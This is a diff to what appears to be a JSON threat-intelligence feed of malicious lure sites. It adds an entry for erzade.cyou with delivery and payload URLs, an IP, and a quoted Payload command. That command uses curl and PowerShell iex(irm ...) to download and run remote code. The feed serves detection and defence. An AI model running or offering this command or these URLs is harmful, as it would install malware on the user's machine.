@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "erzade.cyou",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "172.67.222.101"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxdjb9xt01at0omler3ssuqe",
+    "ScannedAt": "2026-12-07T17:18:46.067000+00:00"
+  },
+  {
     "UrlDomain": "smartcarting.co.uk",
     "DeliveryUrl": [
       "browse-gh-codes.beer",
